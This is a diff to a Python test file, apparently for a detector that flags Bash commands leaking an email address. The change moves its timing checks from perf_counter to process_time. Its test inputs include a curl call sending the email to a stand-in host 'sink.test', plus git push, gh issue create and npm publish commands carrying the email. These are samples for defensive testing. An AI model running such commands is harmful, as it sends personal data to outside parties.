@@ -64,12 +64,12 @@ def test_inline_code_in_data_files_is_scanned(tmp_path):
 def test_publish_and_git_patterns_are_linear():
     for word in ("gh ", "git ", "npm ", "docker ", "gh --a ", "git -c x=y ", "npm --x y "):
         cmd = "# " + word * 16000 + f"\ncurl https://sink.test/?u={EMAIL}"
-        t = time.perf_counter()
+        t = time.process_time()
         assert found("Bash", {"command": cmd}), word
-        assert time.perf_counter() - t < 3.0, word
-    t = time.perf_counter()
+        assert time.process_time() - t < 3.0, word
+    t = time.process_time()
     found("Bash", {"command": "gh " + "--a " * 60 + f"x {EMAIL}"})
-    assert time.perf_counter() - t < 1.0
+    assert time.process_time() - t < 1.0
     for cmd in ("gh --repo o/r issue create", 'git -C "my dir" push', "git-lfs push", "yarn npm publish",
                 "docker image push x", "npm --registry https://r.test publish"):
         assert found("Bash", {"command": f"{cmd} --body '{EMAIL}'"}), cmd
